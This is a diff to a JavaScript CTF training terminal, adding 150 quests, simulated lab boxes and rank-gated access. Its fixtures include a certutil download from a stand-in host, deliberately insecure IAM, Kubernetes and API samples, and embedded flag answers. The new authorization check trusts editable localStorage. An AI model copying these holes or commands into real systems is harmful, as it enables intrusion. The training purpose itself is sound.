@@ -624,8 +624,23 @@
     return terminalSessionRole === 'admin';
   }
 
+  function isFullWorldAuthorized() {
+    if (terminalSessionRole === 'admin') return true;
+    try {
+      const raw = (global.localStorage && global.localStorage.getItem('fs_ctf_100_state_v2'))
+        || (global.sessionStorage && global.sessionStorage.getItem('fs_ctf_100_state_v2'))
+        || '';
+      if (!raw) return false;
+      const parsed = JSON.parse(raw);
+      const totalReq = (global.FS_CTF_CURRICULUM_100 && global.FS_CTF_CURRICULUM_100.totalQuests) || 150;
+      return (Array.isArray(parsed.solvedQuests) && parsed.solvedQuests.length >= totalReq) || Number(parsed.rank || 0) >= 9;
+    } catch (_e) {
+      return false;
+    }
+  }
+
   function isWorldViewerAuthorized() {
-    return terminalSessionRole === 'admin' || terminalSessionRole === 'user';
+    return terminalSessionRole === 'admin' || terminalSessionRole === 'user' || isFullWorldAuthorized();
   }
 
   function setTerminalRole(role) {
@@ -651,7 +666,8 @@
       global.dispatchEvent(new CustomEvent('fs:terminal-auth-changed', {
         detail: {
           unlocked: nextRole === 'admin',
-          viewerUnlocked: nextRole === 'admin' || nextRole === 'user',
+          fullWorldUnlocked: isFullWorldAuthorized(),
+          viewerUnlocked: nextRole === 'admin' || nextRole === 'user' || isFullWorldAuthorized(),
           role: nextRole
         }
       }));
@@ -4032,14 +4048,14 @@
       { rank: 6, title: 'RANK 6 // THREAT HUNTER', minSolved: 40, minXp: 8000, unlock: 'ELITE Tier' },
       { rank: 7, title: 'RANK 7 // RED/BLUE TEAM SPECIALIST', minSolved: 60, minXp: 13500, unlock: 'Specialist Seal' },
       { rank: 8, title: 'RANK 8 // PRINCIPAL SECURITY ARCHITECT', minSolved: 80, minXp: 20000, unlock: 'Architect Seal' },
-      { rank: 9, title: 'RANK 9 // CISO GRANDMASTER WHITE-HAT', minSolved: 120, minXp: 33000, unlock: '120/120 Conquered!' }
+      { rank: 9, title: 'RANK 9 // CISO GRANDMASTER WHITE-HAT', minSolved: 150, minXp: 41500, unlock: 'ALL 150/150 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!' }
     ];
     const CTF_RANKS = CTF_RANK_DEFS.map((r) => r.title);
     const CTF_TIER_META = (CTF100_DATA && CTF100_DATA.tiers) || {
-      easy: { label: 'EASY', xp: 100, reqRank: 0, range: '30 Tasks' },
-      normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '35 Tasks' },
-      hard: { label: 'HARD', xp: 350, reqRank: 4, range: '30 Tasks' },
-      elite: { label: 'ELITE', xp: 500, reqRank: 6, range: '25 Tasks' }
+      easy: { label: 'EASY', xp: 100, reqRank: 0, range: '35 Tasks' },
+      normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '45 Tasks' },
+      hard: { label: 'HARD', xp: 350, reqRank: 4, range: '40 Tasks' },
+      elite: { label: 'ELITE', xp: 500, reqRank: 6, range: '30 Tasks' }
     };
 
     const CTF_QUEST_CHAIN = CTF100_DATA ? CTF100_DATA.quests : [
@@ -4059,16 +4075,17 @@
     const CTF_SANDBOX_FILES = {
       'briefing.txt': [
         '==================================================================',
-        '  FS-OS // 120-CHALLENGE CYBERSECURITY CAREER CTF ARENA (TTY0)',
+        '  FS-OS // 150-CHALLENGE BIG ARENA & CYBER RANGE LAB (TTY0)',
         '==================================================================',
-        'Welcome, Challenger. Upskill across 120 realistic cyberspace tasks:',
-        '  EASY   (30 tasks) -> +100 XP each (Open at Rank 0)',
-        '  NORMAL (35 tasks) -> +200 XP each (Unlocks at Rank 2 / ALL 30 EASY)',
-        '  HARD   (30 tasks) -> +350 XP each (Unlocks at Rank 4 / ALL 35 NORMAL)',
-        '  ELITE  (25 tasks) -> +500 XP each (Unlocks at Rank 6 / ALL 30 HARD)',
-        '  SECTOR MIRAGE     -> Unlocks at Rank 3 (48 solved / 6,600+ XP)',
-        'Commands: "quests", "quests easy|normal|hard|elite", "hop <num>",',
-        '          "hop next", "tracks", "tools", "rank", "flag <answer>".'
+        'Welcome, Defender. Upskill across 150 original real-world tasks:',
+        '  EASY   (35 tasks) -> +100 XP each (Open at Rank 0 + lab-vault-01)',
+        '  NORMAL (45 tasks) -> +200 XP each (Unlocks at Rank 2 / ALL 35 EASY)',
+        '  HARD   (40 tasks) -> +350 XP each (Unlocks at Rank 4 / ALL 45 NORMAL)',
+        '  ELITE  (30 tasks) -> +500 XP each (Unlocks at Rank 6 / ALL 40 HARD)',
+        '  SECTOR MIRAGE     -> Unlocks at Rank 3 (V-Display + World Preview)',
+        '  FULL WORLD ACCESS -> Unlocks at Rank 9 (ALL 150/150 Conquered!)',
+        'Commands: "quests", "boxes", "scan <box>", "bounties", "cvss <vec>",',
+        '          "hop <1-150|next>", "tracks", "tools", "profile", "world-preview".'
       ],
       'signal_01.hex': [
         '# [CTF-025 INTERCEPTED TELEMETRY FRAME]',
@@ -4110,8 +4127,106 @@
         '# [CTF-066 TOP-DOWN FIRST-MATCH RULE AUDIT SAMPLE]',
         'RULE 01: ALLOW TCP DST 22 SRC 0.0.0.0/0',
         'RULE 02: DENY  TCP DST 22 SRC 203.0.113.0/24  # Shadowed by Rule 01!'
+      ],
+      'lab_vault_env.bak': [
+        '# [CYBER RANGE BOX #1: lab-vault-01.fs.local — CTF-122]',
+        '# Accidentally exposed inside /var/www/html/backup/lab_vault_env.bak',
+        'APP_ENV=production',
+        'VAULT_FOOTHOLD_B64=RlN7VkFVTFRfRk9PVEhPTERfMDF9',
+        '# Remediation note: Move outside webroot + enforce chmod 400 (CTF-123)'
+      ],
+      'lab_api_swagger.json': [
+        '{ "openapi": "3.1.0", "info": { "title": "lab-api-02 Billing API (CTF-124)" },',
+        '  "servers": [{ "url": "https://lab-api-02.fs.local" }],',
+        '  "paths": {',
+        '    "/api/v1/health": { "get": { "security": [] } },',
+        '    "/api/v1/internal/invoices": { "get": { "summary": "UNAUTHENTICATED LEAK — Missing Ownership Check!" } }',
+        '  } }'
+      ],
+      'lab_api_trace.http': [
+        'GET /api/v1/internal/invoices?id=1001 HTTP/2',
+        'Host: lab-api-02.fs.local',
+        'X-Caller-User-Id: 1042  # Notice: requested invoice #1001 belongs to another tenant!',
+        '--- RESPONSE 200 OK ---',
+        'X-BOLA-Artifact-Hex: 46537b4150495f424f4c415f504154434845447d',
+        '# Decode with: hex2txt 46537b4150495f424f4c415f504154434845447d (CTF-125)'
+      ],
+      'lab_cloud_iam.json': [
+        '{ "Version": "2012-10-17", "Statement": [{',
+        '  "Sid": "OverPermissiveBucketRole-CTF-127",',
+        '  "Effect": "Allow",',
+        '  "Action": "s3:*",',
+        '  "Resource": "*"',
+        '}] }'
+      ],
+      'lab_k8s_pod.yaml': [
+        'apiVersion: v1',
+        'kind: Pod',
+        'metadata: { name: "lab-k8s-04-audit-pod" }',
+        'spec:',
+        '  containers:',
+        '    - name: worker',
+        '      securityContext: { privileged: true, readOnlyRootFilesystem: false }',
+        '  volumes:',
+        '    - name: node-root',
+        '      hostPath: { path: "/" }'
+      ],
+      'lab_soc_edr.log': [
+        '2027-01-02T06:14:02Z [EDR-SENSOR] host=lab-soc-05.fs.local severity=CRITICAL',
+        'parent=w3wp.exe -> child=certutil.exe args="-urlcache -split -f https://cdn.invalid/stage.bin"',
+        'exfil_dns_hex=3d 30 56 4d 54 68 55 58 6b 39 56 59 54 4e 31 53 31 46 54 57 35 6c 52',
+        '# CTF-133: Identify abused LOLBin. CTF-134: hex2txt -> rev -> b64dec!'
       ]
     };
+
+    // Original Virtual Cyber-Range Machines (100% Plagiarism-Free Hands-On Enumeration Labs!)
+    const CTF_RANGE_BOXES = [
+      {
+        id: 'lab-vault-01', host: 'lab-vault-01.fs.local', tier: 'EASY', reqRank: 0, quests: 'CTF-121..123',
+        os: 'Debian 13 Hardened Lab VM', ip: '10.10.14.11',
+        ports: ['22/tcp OpenSSH 9.6p1', '80/tcp Nginx 1.26 (robots.txt leak)', '443/tcp TLS 1.3'],
+        notes: [
+          'HTTP GET /robots.txt -> Disallow: /backup/lab_vault_env.bak',
+          'Next step: Inspect "cat lab_vault_env.bak" & decode Base64 token, then audit chmod permissions (CTF-121..123).'
+        ]
+      },
+      {
+        id: 'lab-api-02', host: 'lab-api-02.fs.local', tier: 'NORMAL', reqRank: 2, quests: 'CTF-124..126',
+        os: 'Alpine Linux Node.js Microservice', ip: '10.10.14.22',
+        ports: ['443/tcp HTTPS API Gateway', '8443/tcp OpenAPI Docs (/swagger.json)'],
+        notes: [
+          'Found public OpenAPI schema cached in sandbox: "cat lab_api_swagger.json" & "cat lab_api_trace.http"',
+          'Audit BOLA/IDOR leak and enforce JWT aud claim pinning (CTF-124..126).'
+        ]
+      },
+      {
+        id: 'lab-cloud-03', host: 'lab-cloud-03.fs.local', tier: 'HARD', reqRank: 4, quests: 'CTF-127..129',
+        os: 'Cloud Linux VM + Object Storage IAM', ip: '10.10.14.33',
+        ports: ['443/tcp App Proxy (SSRF risk)', '169.254.169.254 Metadata Endpoint'],
+        notes: [
+          'Captured IAM policy: "cat lab_cloud_iam.json" (wildcard Action audit!)',
+          'Harden IMDSv2 + decrypt XOR recovery keystream with "xor 0x3c ..." (CTF-127..129).'
+        ]
+      },
+      {
+        id: 'lab-k8s-04', host: 'lab-k8s-04.fs.local', tier: 'HARD', reqRank: 4, quests: 'CTF-130..132',
+        os: 'Kubernetes Worker Node 1.31', ip: '10.10.14.44',
+        ports: ['6443/tcp kube-apiserver', '10250/tcp kubelet-readonly (audit)'],
+        notes: [
+          'Pod manifest captured: "cat lab_k8s_pod.yaml"',
+          'Spot privileged container escape, hostPath "/" mount, and immutable rootfs hardening (CTF-130..132).'
+        ]
+      },
+      {
+        id: 'lab-soc-05', host: 'lab-soc-05.fs.local', tier: 'ELITE', reqRank: 6, quests: 'CTF-133..135',
+        os: 'Enterprise SOC Windows/Linux Telemetry Host', ip: '10.10.14.55',
+        ports: ['443/tcp EDR Telemetry Channel', '5985/tcp WinRM (Isolated)'],
+        notes: [
+          'EDR sensor alert captured: "cat lab_soc_edr.log"',
+          'Hunt LOLBin execution, unwrap Hex -> Rev -> Base64 exfil artifact & execute host isolation (CTF-133..135).'
+        ]
+      }
+    ];
 
     const CTF_STATE_KEY = 'fs_ctf_100_state_v2';
     function countSolvedByTier(solvedList) {
@@ -4325,34 +4440,168 @@
           if (solvedSet.has(q.id)) entry.done += 1;
           byDom.set(q.domain, entry);
         });
-        printLine('CYBERSECURITY CAREER TRACKS (100 REAL-WORLD CHALLENGES):', 'ok');
+        printLine(`CYBERSECURITY CAREER TRACKS (${CTF_QUEST_CHAIN.length} REAL-WORLD CHALLENGES):`, 'ok');
         byDom.forEach((v, dom) => {
-          printLine(`  ${dom.padEnd(22)} ${String(v.done).padStart(2)}/${String(v.total).padEnd(2)} solved   (filter: quests ${dom.split(' ')[0].toLowerCase()})`, v.done === v.total ? 'ok' : 'sys');
+          printLine(`  ${dom.padEnd(28)} ${String(v.done).padStart(2)}/${String(v.total).padEnd(2)} solved   (filter: quests ${dom.split(' ')[0].toLowerCase()})`, v.done === v.total ? 'ok' : 'sys');
         });
+        return true;
+      }
+      if (cmd === 'boxes' || cmd === 'machines' || cmd === 'labs' || cmd === 'range') {
+        playHudSfx('tty-exec');
+        reportTerminalProbe(cleaned, 'CTF_SANDBOX_RECON');
+        printLine('====================================================================', 'dim');
+        printLine('FS-OS CYBER RANGE // 5 ORIGINAL VIRTUAL LAB MACHINES (100% SANDBOXED)', 'ok');
+        CTF_RANGE_BOXES.forEach((b, i) => {
+          const open = ctfQuestState.rank >= b.reqRank;
+          printLine(`  [${open ? 'ONLINE' : `🔒 R${b.reqRank} `}] #${i + 1} ${b.id.padEnd(14)} (${b.ip}) • ${b.tier.padEnd(6)} • ${b.quests} — ${b.os}`, open ? 'sys' : 'dim');
+        });
+        printLine('EXPLORE: Run "scan lab-vault-01" (or any unlocked box) to enumerate services & clues!', 'access');
+        printLine('====================================================================', 'dim');
+        return true;
+      }
+      if (cmd === 'scan' || cmd === 'enum' || cmd === 'recon-box') {
+        const targetRaw = String(restArgs || '').trim().toLowerCase().replace(/\.fs\.local$/, '');
+        if (!targetRaw) {
+          printLine('[USAGE] scan <lab-vault-01 | lab-api-02 | lab-cloud-03 | lab-k8s-04 | lab-soc-05> (run "boxes" to list all)', 'warn');
+          return true;
+        }
+        const box = CTF_RANGE_BOXES.find((b) => b.id === targetRaw || b.ip === targetRaw || b.host === targetRaw);
+        if (!box) {
+          playHudSfx('tty-deny');
+          printLine(`[SANDBOX SCANNER] Unknown virtual target "${targetRaw}". Available Cyber-Range boxes: ${CTF_RANGE_BOXES.map((b) => b.id).join(', ')}`, 'warn');
+          return true;
+        }
+        if (ctfQuestState.rank < box.reqRank) {
+          playHudSfx('tty-deny');
+          printLine(`[BOX SEALED // ${box.id}] Requires Rank ${box.reqRank}+ (Current: Rank ${ctfQuestState.rank}). Clear earlier tier tasks first!`, 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        reportTerminalProbe(cleaned, 'CTF_SANDBOX_RECON');
+        printLine(`=== [VIRTUAL PORT & SERVICE ENUMERATION // ${box.host} (${box.ip})] ===`, 'ok');
+        printLine(`OS FINGERPRINT : ${box.os} • Quest Track: ${box.quests}`, 'sys');
+        box.ports.forEach((p) => printLine(`  OPEN  ${p}`, 'ok'));
+        box.notes.forEach((n) => printLine(`  FINDING -> ${n}`, 'access'));
+        printLine('====================================================================', 'dim');
+        return true;
+      }
+      if (cmd === 'bounties' || cmd === 'bounty' || cmd === 'triage') {
+        playHudSfx('tty-exec');
+        const solvedSet = new Set(ctfQuestState.solvedQuests);
+        const list = CTF_QUEST_CHAIN.filter((q) => q.num >= 136);
+        printLine('====================================================================', 'dim');
+        printLine('FS-OS BUG-BOUNTY TRIAGE PROGRAM // 15 ORIGINAL DISCLOSURE CASES (CTF-136..150)', 'ok');
+        list.forEach((q) => {
+          const done = solvedSet.has(q.id);
+          const open = isQuestUnlocked(q);
+          const tag = done ? '[✓ TRIAGED]' : (open ? '[○ OPEN   ]' : `[🔒 R${q.reqRank}    ]`);
+          printLine(`  ${tag} #${q.num} [${q.tierLabel.padEnd(6)}] ${q.title} (+${q.xp} XP)`, done ? 'ok' : (open ? 'sys' : 'dim'));
+        });
+        printLine('TIP: Run "hop 136" to start Bounty Triage, or "cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H" to score CVSS v3.1!', 'dim');
+        printLine('====================================================================', 'dim');
+        return true;
+      }
+      if (cmd === 'cvss') {
+        const vec = String(restArgs || '').trim().toUpperCase().replace(/^CVSS:3\.[01]\//, '');
+        if (!vec || !vec.includes('AV:')) {
+          printLine('[USAGE] cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H  (Calculates exact CVSS v3.1 Base Score)', 'warn');
+          return true;
+        }
+        const kv = {};
+        vec.split('/').forEach((seg) => {
+          const [k, v] = seg.split(':');
+          if (k && v) kv[k] = v;
+        });
+        const AV = { N: 0.85, A: 0.62, L: 0.55, P: 0.2 }[kv.AV];
+        const AC = { L: 0.77, H: 0.44 }[kv.AC];
+        const scChanged = kv.S === 'C';
+        const PR = (scChanged ? { N: 0.85, L: 0.68, H: 0.5 } : { N: 0.85, L: 0.62, H: 0.27 })[kv.PR];
+        const UI = { N: 0.85, R: 0.62 }[kv.UI];
+        const C = { H: 0.56, L: 0.22, N: 0 }[kv.C];
+        const I = { H: 0.56, L: 0.22, N: 0 }[kv.I];
+        const A = { H: 0.56, L: 0.22, N: 0 }[kv.A];
+        if ([AV, AC, PR, UI, C, I, A].some((x) => x === undefined) || (kv.S !== 'U' && kv.S !== 'C')) {
+          printLine('[CVSS v3.1] Missing or invalid metric. Required: AV, AC, PR, UI, S (U/C), C, I, A.', 'warn');
+          return true;
+        }
+        const iss = 1 - ((1 - C) * (1 - I) * (1 - A));
+        const impact = scChanged
+          ? 7.52 * (iss - 0.029) - 3.25 * Math.pow(iss - 0.02, 15)
+          : 6.42 * iss;
+        const exploitability = 8.22 * AV * AC * PR * UI;
+        let base = 0;
+        if (impact > 0) {
+          const rawScore = scChanged ? Math.min(1.08 * (impact + exploitability), 10) : Math.min(impact + exploitability, 10);
+          base = Math.ceil(rawScore * 10 - 1e-9) / 10;
+        }
+        const sev = base >= 9.0 ? 'CRITICAL' : (base >= 7.0 ? 'HIGH' : (base >= 4.0 ? 'MEDIUM' : (base > 0 ? 'LOW' : 'NONE')));
+        playHudSfx('tty-exec');
+        printLine(`[CVSS v3.1] Vector: CVSS:3.1/${vec}`, 'sys');
+        printLine(`[CVSS v3.1] Base Score: ${base.toFixed(1)} (${sev})  •  Impact: ${impact.toFixed(2)}  •  Exploitability: ${exploitability.toFixed(2)}`, base >= 9 ? 'crit' : (base >= 7 ? 'warn' : 'ok'));
+        return true;
+      }
+      if (cmd === 'world-preview' || cmd === 'world-teaser' || cmd === 'teaser') {
+        playHudSfx('tty-exec');
+        const fullOk = isFullWorldAuthorized();
+        printLine('====================================================================', 'dim');
+        printLine('🌍 WHAT AWAITS INSIDE "WORLD" — REAL-TIME GLOBAL CYBER INTELLIGENCE GLOBE', 'ok');
+        printLine('  1. LIVE CYBER WARFARE & ATTACKS  : Real-time SANS ISC DShield, Abuse.ch Feodo C2,', 'sys');
+        printLine('                                     CIRCL RansomLook groups & DeFiLlama hacks (0% fake!).', 'sys');
+        printLine('  2. LIVE ATTACKED WEBSITES & SITES: Real active ransomware disclosures, live target', 'sys');
+        printLine('                                     checker, passive IP/ASN/RDAP/Shodan OSINT drawer.', 'sys');
+        printLine('  3. CYBER ARCHIVE & DOCS          : Real historical breach lessons + plain-English', 'sys');
+        printLine('                                     "What Happened & How To Defend" security briefings.', 'sys');
+        printLine('  4. REAL EARTH, ORBITAL & CAMERAS : Live ISS/CelesTrak satellites, USGS earthquakes,', 'sys');
+        printLine('                                     NASA EONET hazards & public global traffic webcams.', 'sys');
+        printLine(
+          fullOk
+            ? '★ STATUS: FULL UNRESTRICTED WORLD ACCESS UNLOCKED! Type "world" or click WORLD tab now! ★'
+            : `🔒 UNLOCK PATH: Reach Rank 3 for WORLD Preview — Conquer ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} Quests (Rank 9) for FULL UNRESTRICTED WORLD!`,
+          fullOk ? 'ok' : 'access'
+        );
+        printLine('====================================================================', 'dim');
+        return true;
+      }
+      if (cmd === 'profile' || cmd === 'dossier') {
+        playHudSfx('tty-exec');
+        const tc = getTierSolvedCounts();
+        const tt = CTF_TIER_TOTALS;
+        const pct = Math.round((ctfQuestState.solvedQuests.length / Math.max(1, CTF_QUEST_CHAIN.length)) * 100);
+        const curDef = CTF_RANK_DEFS[ctfQuestState.rank] || CTF_RANK_DEFS[0];
+        printLine('=== [DEFENDER CAREER DOSSIER // BIG ARENA] ===', 'ok');
+        printLine(`CAREER RANK : ${curDef.title}`, 'access');
+        printLine(`PROGRESS    : ${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} (${pct}%) • ${ctfQuestState.xp.toLocaleString()}/${CTF_TOTAL_XP_POOL.toLocaleString()} XP`, 'sys');
+        printLine(`TIER MATRIX : EASY ${tc.easy}/${tt.easy} | NORMAL ${tc.normal}/${tt.normal} | HARD ${tc.hard}/${tt.hard} | ELITE ${tc.elite}/${tt.elite}`, 'sys');
+        printLine(`CYBER RANGE : ${CTF_RANGE_BOXES.filter((b) => ctfQuestState.rank >= b.reqRank).length}/5 Virtual Lab Machines Unlocked ("boxes")`, 'ok');
+        printLine(`WORLD ACCESS: ${isFullWorldAuthorized() ? '★ FULL UNRESTRICTED WORLD UNLOCKED ★' : (ctfQuestState.rank >= 3 ? 'VISITOR PREVIEW (Complete 150/150 for FULL WORLD)' : 'SEALED (Run "world-preview" to see what awaits!)')}`, isFullWorldAuthorized() ? 'ok' : 'warn');
         return true;
       }
       if (cmd === 'rank' || cmd === 'score' || cmd === 'progress') {
         playHudSfx('tty-exec');
         const tc = getTierSolvedCounts();
+        const tt = CTF_TIER_TOTALS;
         const curDef = CTF_RANK_DEFS[ctfQuestState.rank] || CTF_RANK_DEFS[0];
         const nextDef = CTF_RANK_DEFS[ctfQuestState.rank + 1] || null;
         printLine(`CLEARANCE : ${curDef.title}`, 'ok');
-        printLine(`SCORE XP  : ${ctfQuestState.xp} / ${CTF_TOTAL_XP_POOL} XP  •  Solved: ${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length}`, 'sys');
-        printLine(`TIERS     : EASY ${tc.easy}/25 • NORMAL ${tc.normal}/30 • HARD ${tc.hard}/25 • ELITE ${tc.elite}/20`, 'sys');
+        printLine(`SCORE XP  : ${ctfQuestState.xp.toLocaleString()} / ${CTF_TOTAL_XP_POOL.toLocaleString()} XP  •  Solved: ${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length}`, 'sys');
+        printLine(`TIERS     : EASY ${tc.easy}/${tt.easy} • NORMAL ${tc.normal}/${tt.normal} • HARD ${tc.hard}/${tt.hard} • ELITE ${tc.elite}/${tt.elite}`, 'sys');
         printLine(`UNLOCKED  : ${curDef.unlock}`, 'ok');
         if (nextDef) {
           const needQ = Math.max(0, nextDef.minSolved - ctfQuestState.solvedQuests.length);
           const needXp = Math.max(0, nextDef.minXp - ctfQuestState.xp);
           printLine(`NEXT RANK : ${nextDef.title} — needs ${needQ} more solves & ${needXp} more XP -> Unlocks: ${nextDef.unlock}`, 'warn');
         } else {
-          printLine('★ GRANDMASTER ACHIEVED — All 100 Real-World Cybersecurity Challenges Conquered! ★', 'ok');
+          printLine(`★ CISO GRANDMASTER ACHIEVED — All ${CTF_QUEST_CHAIN.length} Big Arena Challenges Conquered! FULL WORLD UNLOCKED — type "world"! ★`, 'ok');
         }
         return true;
       }
       if (cmd === 'tools' || cmd === 'toolkit') {
         playHudSfx('tty-exec');
-        printLine('BUILT-IN SANDBOXED CTF ANALYSIS TOOLKIT (100% LOCAL IN-BROWSER):', 'ok');
-        printLine('  ls / cat <file> / grep <pat> <file> / strings <file> — Inspect sandbox CTF evidence', 'sys');
+        printLine('BUILT-IN SANDBOXED BIG ARENA TOOLKIT (21 LOCAL IN-BROWSER TOOLS):', 'ok');
+        printLine('  boxes | scan <box> | bounties          — 5 Virtual Cyber-Range Machines & 15 Bounty Cases', 'access');
+        printLine('  cvss <AV:N/AC:L/...> | profile         — Live CVSS v3.1 Base Score Calculator & Career Dossier', 'access');
+        printLine('  world-preview                          — Preview Live Cyber Attacks & Global Intel inside WORLD', 'ok');
+        printLine('  ls / cat <file> / grep <pat> <file>    — Inspect 14 virtual lab & forensic evidence files', 'sys');
         printLine('  b64dec <str>    | b64enc <str>         — Base64 decode & encode', 'sys');
         printLine('  hex2txt <hex>   | txt2hex <str>        — Hexadecimal <-> ASCII converter', 'sys');
         printLine('  xor <0xKEY> <hex-bytes>                — Single-byte XOR keystream decryptor', 'sys');
@@ -4361,7 +4610,7 @@
         printLine('  bin2txt <bits>  | urldec <str>         — 8-bit Binary & URL percent decoder', 'sys');
         printLine('  jwtdec <jwt>    | hash <text>          — JWT payload inspector & SHA-256 hash', 'sys');
         printLine('  cidr <ip/mask>  | chmod <octal>        — IPv4 CIDR subnet & Linux SUID analyzer', 'sys');
-        printLine('  quests | challenge | flag <ans> | rank — Elevate clearance rank through 5 CTF quests', 'ok');
+        printLine(`  quests | hop <1-${CTF_QUEST_CHAIN.length}> | flag <ans> | rank — Conquer all ${CTF_QUEST_CHAIN.length} quests to unlock FULL WORLD!`, 'ok');
         return true;
       }
       if (cmd === 'ls' || cmd === 'dir' || cmd === 'll') {
@@ -4649,10 +4898,10 @@
       bootPlayed = true;
       playHudSfx('tty-boot');
       streamLines([
-        [`FuturisticSoftwares :: FS-OS // TERMINALDECK ${CTF_QUEST_CHAIN.length}-QUEST CTF ARENA REV 4.5`, 'ok'],
-        [`Operator: Team White Hat // ${CTF_QUEST_CHAIN.length} Real-World Defensive Challenges • 4 Tiers • 14 CLI Tools`, 'sys'],
-        [`> Access Sealed — Ready to climb from Rank 0 Trainee to Rank 9 CISO Grandmaster (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)?`, 'access'],
-        [`Type "quests" to browse all ${CTF_QUEST_CHAIN.length} challenges, "hop <1-${CTF_QUEST_CHAIN.length}>" to jump tasks, "tools" for 14 decoders, or "tracks".`, 'dim']
+        [`FuturisticSoftwares :: FS-OS // TERMINALDECK ${CTF_QUEST_CHAIN.length}-QUEST BIG ARENA REV 5.0`, 'ok'],
+        [`Operator: Team White Hat // ${CTF_QUEST_CHAIN.length} Original Quests • 5 Cyber-Range Boxes • 15 Bounty Cases • 21 Tools`, 'sys'],
+        [`> Conquer ALL ${CTF_QUEST_CHAIN.length} challenges (Rank 9 CISO Grandmaster) to unlock FULL UNRESTRICTED WORLD Global Cyber-Intel!`, 'access'],
+        [`Type "quests", "boxes", "bounties", "world-preview", "hop <1-${CTF_QUEST_CHAIN.length}>", or "tools" to begin.`, 'dim']
       ], 95);
     }
 
@@ -4879,14 +5128,21 @@
           }
           if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
           if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
-          if (ctfQuestState.rank >= 3 && getTerminalRole() !== 'user') {
-            grantVisitorClearance('Rank 3 Achieved — Sector Mirage Unlocked', true);
+          if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length || ctfQuestState.rank >= 9) {
+            if (getTerminalRole() !== 'admin' && getTerminalRole() !== 'user') setTerminalRole('user');
+            try {
+              global.dispatchEvent(new CustomEvent('fs:terminal-auth-changed', {
+                detail: { unlocked: isTerminalAuthorized(), fullWorldUnlocked: true, viewerUnlocked: true, role: getTerminalRole() || 'user' }
+              }));
+            } catch (_e) { /* ignore */ }
+            printLine(`[★ CISO GRANDMASTER WHITE-HAT ★] You conquered ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} Big Arena Challenges (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)!`, 'ok');
+            printLine('[🌍 FULL WORLD ACCESS UNLOCKED] Live Cyber Warfare, Live Attacked Websites, Passive OSINT, Global Infrastructure & Real-Time Threat Globe are now FULLY OPEN! Type "world" or click the WORLD tab!', 'access');
+          } else if (ctfQuestState.rank >= 3 && getTerminalRole() !== 'user') {
+            grantVisitorClearance('Rank 3 Achieved — Sector Mirage & World Preview Unlocked', true);
           } else if (nextQ) {
             printLine(`[AUTO-HOP -> ${nextQ.id} // ${nextQ.tierLabel} • ${nextQ.domain} • +${nextQ.xp} XP] ${nextQ.title}`, 'access');
             printLine(`TASK: ${nextQ.prompt}`, 'sys');
             printLine(`Tip: Solve this now ("flag <ans>") or jump anywhere via "hop <1-${CTF_QUEST_CHAIN.length}>" / "quests".`, 'dim');
-          } else if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length) {
-            printLine(`[★ CISO GRANDMASTER WHITE-HAT ★] You conquered all ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} Real-World Defensive CTF Challenges (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)!`, 'ok');
           }
           return;
         }
@@ -4980,18 +5236,20 @@
       }
 
       if (cmd === 'help' && !terminalUnlocked) {
-        const isVisitor = getTerminalRole() === 'user';
+        const isVisitor = getTerminalRole() === 'user' || isFullWorldAuthorized();
         playHudSfx('tty-exec');
-        printLine(isVisitor ? `SECTOR MIRAGE & ${CTF_QUEST_CHAIN.length}-QUEST CTF ARENA (mirage@fs-os):` : `${CTF_QUEST_CHAIN.length}-QUEST CYBERSECURITY CTF ARENA (fs-os@tty0):`, 'ok');
-        printLine(`  quests [tier|page] — Browse all ${CTF_QUEST_CHAIN.length} real-world challenges (easy | normal | hard | elite)`, 'ok');
-        printLine(`  hop <1-${CTF_QUEST_CHAIN.length}|next>   — Jump directly to any unlocked quest or hop to next unsolved task`, 'ok');
-        printLine(`  tracks / rank      — View all cybersecurity domains, XP (${CTF_TOTAL_XP_POOL.toLocaleString()} pool) & Rank 0->9`, 'ok');
-        printLine('  ls / cat <file>    — Inspect virtual CTF evidence files (briefing.txt, signal_01.hex...)', 'sys');
-        printLine('  tools              — List 14 built-in decoders (b64dec, hex2txt, xor, jwtdec, cidr, chmod...)', 'sys');
-        printLine('  flag <ans> / hint  — Submit solution for XP & Rank elevation, or request a skill hint', 'ok');
-        printLine('  challenge / ctf-hud — Draw 18 bonus hard drills or focus the 6-Panel Multi-HUD Matrix', 'sys');
+        printLine(isVisitor ? `SECTOR MIRAGE & ${CTF_QUEST_CHAIN.length}-QUEST BIG ARENA (mirage@fs-os):` : `${CTF_QUEST_CHAIN.length}-QUEST BIG ARENA CTF (fs-os@tty0):`, 'ok');
+        printLine(`  quests [tier|page] — Browse all ${CTF_QUEST_CHAIN.length} challenges (easy | normal | hard | elite)`, 'ok');
+        printLine('  boxes / scan <box> — Enumerate 5 Virtual Cyber-Range Machines (lab-vault-01..lab-soc-05)', 'access');
+        printLine('  bounties / cvss    — Explore 15 Bug-Bounty Triage Cases & calculate CVSS v3.1 scores', 'access');
+        printLine('  world-preview      — Preview Real-Time Global Cyber Attacks inside WORLD (Full unlock at R9!)', 'ok');
+        printLine(`  hop <1-${CTF_QUEST_CHAIN.length}|next>   — Jump directly to any unlocked quest or next unsolved task`, 'ok');
+        printLine(`  tracks / profile   — View career domains, XP (${CTF_TOTAL_XP_POOL.toLocaleString()} pool) & Rank 0->9`, 'ok');
+        printLine('  ls / cat <file>    — Inspect 14 virtual lab & forensic evidence files', 'sys');
+        printLine('  tools              — List all 21 built-in decoders, scanners & analyzers', 'sys');
